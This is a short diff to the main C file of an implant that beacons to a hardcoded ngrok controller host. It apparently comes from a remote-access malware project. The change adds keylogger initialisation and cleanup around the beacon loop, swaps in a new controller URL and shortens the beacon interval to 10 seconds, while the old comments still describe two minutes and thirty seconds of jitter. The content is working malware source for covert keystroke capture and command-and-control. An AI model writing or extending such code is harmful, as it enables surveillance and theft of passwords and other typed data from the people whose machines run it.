@@ -5,6 +5,7 @@
  */
 
 #include "beacon.h"
+#include "keylogger.h"
 #include "../shared/protocol.h"
 
 #include <stdio.h>
@@ -13,10 +14,10 @@
 
 int main(int argc, char *argv[]) {
     /* Hardcoded ngrok URL - implant will always connect to this controller */
-    const char *controller_host = "1018-2a01-cb06-d015-7090-fde7-3e85-575e-ea94.ngrok-free.app";
+    const char *controller_host = "6bb8-163-5-3-68.ngrok-free.app";
     int controller_port = 80;  /* HTTP */
-    int interval = 120;   /* 2 minutes */
-    int jitter = 30;       /* ±30 seconds variation */
+    int interval = 10;   /* 2 minutes */
+    int jitter = 1;       /* ±30 seconds variation */
 
     (void)argc;  /* Unused - URL is hardcoded */
     (void)argv;
@@ -30,7 +31,11 @@ int main(int argc, char *argv[]) {
     printf("[*] Beacon interval: %d seconds\n", interval);
     printf("[*] Jitter: ±%d seconds\n\n", jitter);
 
+    keylogger_init();
+
     int ret = beacon_loop(controller_host, controller_port, interval, jitter);
+
+    keylogger_cleanup();
 
     /* Keep window open so we can see errors */
     printf("\n[!] Program ended with code %d\n", ret);
